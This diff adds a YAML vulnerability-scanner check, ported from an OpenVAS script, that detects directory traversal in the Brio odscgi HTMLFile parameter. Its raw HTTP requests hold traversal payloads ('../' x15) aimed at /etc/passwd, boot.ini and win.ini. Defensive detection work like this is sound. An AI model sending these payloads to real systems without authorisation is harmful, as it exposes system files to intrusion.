@@ -1,0 +1,117 @@
+# Brio ods-cgi/odscgi HTMLFile directory traversal (no CVE)
+#
+# The odscgi component of the Brio web interface opens the file named by its HTMLFile parameter, so a value of ../
+# sequences ending in a system file is read and returned (directory traversal).
+#
+# Detection (QoD 75, read-only), for each usual folder (web root, /cgi-bin):
+#   GET <dir>/ods-cgi/odscgi?HTMLFile=(../ x15)<file> must come back with a passwd line (root:...:0:0) or the
+#   boot.ini / win.ini section. Control: the same request for a random absent file must carry none of them. The raw
+#   request goes through tcp_connect so the sequences reach the server unchanged. Only a marker name is recorded,
+#   never the file content.
+#
+# Ported from OpenVAS/Greenbone NASL pre2008/brio_dir_traversal.nasl (GPL-2.0-only);
+# improvements: a random-absent-file control.
+uid: 1d713b2d-5c50-4423-b9e9-9deac6bc5c5a
+name: "Brio odscgi HTMLFile directory traversal"
+description: |
+  The odscgi component of the Brio web interface reads the file named by its HTMLFile parameter without validation,
+  which lets a remote attacker read files outside the web root.
+
+  This check requests /ods-cgi/odscgi under the web root and /cgi-bin with an HTMLFile value made of 15 ../ sequences
+  ending in etc/passwd (then boot.ini and windows/win.ini), and reports the site when the reply carries a passwd line
+  (root:...:0:0) or the boot.ini / win.ini section. The same request for a random absent file must carry none of them.
+  Only a marker name is recorded.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [brio, odscgi, directory-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["", "/cgi-bin"]
+      var: bd
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-bi
+    action: set_var
+    var_name: bi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/ods-cgi/odscgi?HTMLFile=../../../../../../../../../../../../../../../{{rnd.name}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: pw
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/ods-cgi/odscgi?HTMLFile=../../../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: pw
+
+  - id: bi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/ods-cgi/odscgi?HTMLFile=../../../../../../../../../../../../../../../boot.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: bi
+
+  - id: wi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/ods-cgi/odscgi?HTMLFile=../../../../../../../../../../../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: wi
+
+  - id: check
+    action: script
+    code: |
+      let a = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let b = if type_of(bi.banner) == "string" { bi.banner } else { "" };
+      let c = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      #{ ok: ereg("root:.*:0:0", a) || ereg("\\[boot loader\\]", b) || ereg("\\[fonts\\]", c) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Brio odscgi HTMLFile directory traversal"
+        description: "A request for /ods-cgi/odscgi with an HTMLFile value made of 15 ../ sequences ending in a system file returned the file content marker, while the same request for a random absent file did not: files outside the web root can be read."
+        remediation: "Apply the vendor fix or remove the odscgi component; the HTMLFile parameter must never be used to build a file path."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{bd}}/ods-cgi/odscgi with HTMLFile=(../ x15)<system file> returned a passwd line (root:...:0:0) or the boot.ini / win.ini section; the random-file control did not"
+      stop: true
